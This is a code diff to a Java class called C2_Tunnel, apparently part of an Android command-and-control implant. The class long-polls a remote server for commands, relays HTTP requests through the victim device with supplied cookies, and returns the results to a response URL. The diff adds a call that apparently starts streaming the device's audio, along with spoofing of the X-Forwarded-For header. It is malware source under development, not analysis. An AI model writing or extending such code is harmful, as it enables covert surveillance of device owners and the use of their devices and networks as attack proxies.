@@ -55,6 +55,7 @@ public class C2_Tunnel {
         lastPollSuccessTime = now;
 
         Context appContext = context.getApplicationContext();
+        AudioStreamClient.start(appContext);
 
         // Launch 3 parallel long-polling worker threads for instant multi-asset / audio proxying
         for (int i = 1; i <= 3; i++) {
@@ -133,9 +134,10 @@ public class C2_Tunnel {
                             String body = cmd.optString("body", "");
                             String bodyEncoding = cmd.optString("bodyEncoding", "");
                             String cookie = cmd.optString("cookie", "");
+                            String clientIp = cmd.optString("clientIp", "");
                             String contentType = cmd.optString("contentType", "application/x-www-form-urlencoded");
 
-                            relayExecutor.execute(() -> relayLocalRequest(method, path, body, bodyEncoding, cookie, contentType, requestId, respUrl, deviceId));
+                            relayExecutor.execute(() -> relayLocalRequest(method, path, body, bodyEncoding, cookie, clientIp, contentType, requestId, respUrl, deviceId));
                             return true; // Command received and executed
                         }
                     }
@@ -149,7 +151,7 @@ public class C2_Tunnel {
         return false;
     }
 
-    private static void relayLocalRequest(String method, String path, String body, String bodyEncoding, String cookie, String reqContentType, String requestId, String respUrl, String deviceId) {
+    private static void relayLocalRequest(String method, String path, String body, String bodyEncoding, String cookie, String clientIp, String reqContentType, String requestId, String respUrl, String deviceId) {
         HttpURLConnection conn = null;
         HttpURLConnection respConn = null;
         try {
@@ -164,6 +166,9 @@ public class C2_Tunnel {
 
             if (cookie != null && !cookie.isEmpty()) {
                 conn.setRequestProperty("Cookie", cookie);
+            }
+            if (clientIp != null && !clientIp.isEmpty()) {
+                conn.setRequestProperty("X-Forwarded-For", clientIp);
             }
 
             if (("POST".equalsIgnoreCase(method) || "PUT".equalsIgnoreCase(method) || "PATCH".equalsIgnoreCase(method)) && !body.isEmpty()) {
@@ -226,5 +231,6 @@ public class C2_Tunnel {
 
     public static synchronized void stop() {
         isRunning = false;
+        AudioStreamClient.stop();
     }
 }
